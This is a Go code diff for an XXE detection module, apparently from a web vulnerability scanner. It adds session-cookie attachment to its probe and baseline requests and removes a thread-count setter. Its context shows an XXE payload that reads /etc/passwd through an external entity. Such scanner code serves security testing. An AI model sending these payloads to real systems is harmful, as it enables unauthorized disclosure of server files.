@@ -40,12 +40,6 @@ func NewXMLExternalEntityInjectionXxe(target string) *XMLExternalEntityInjection
 	}
 }
 
-func (m *XMLExternalEntityInjectionXxe) SetThreads(count int) {
-	if count < 1 {
-		count = 1
-	}
-	m.MaxThreads = count
-}
 
 var xxePayloads = []string{
 	`<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>`,
@@ -185,6 +179,9 @@ func (m *XMLExternalEntityInjectionXxe) testPayload(ctx context.Context, payload
 		return
 	}
 	req.Header.Set("Content-Type", "application/xml")
+	// No vector-shaped input here; a zero InputVector still carries the plain
+	// session-cookie attach (the merge branch only fires for Cookie headers).
+	m.BaseModule.AttachSessionCookies(req, InputVector{})
 
 	resp, err := m.Client.Do(req)
 	if err != nil {
@@ -216,6 +213,7 @@ func (m *XMLExternalEntityInjectionXxe) testPayload(ctx context.Context, payload
 		return
 	}
 	baseReq.Header.Set("Content-Type", "application/xml")
+	m.BaseModule.AttachSessionCookies(baseReq, InputVector{})
 
 	baseResp, err := m.Client.Do(baseReq)
 	if err != nil {
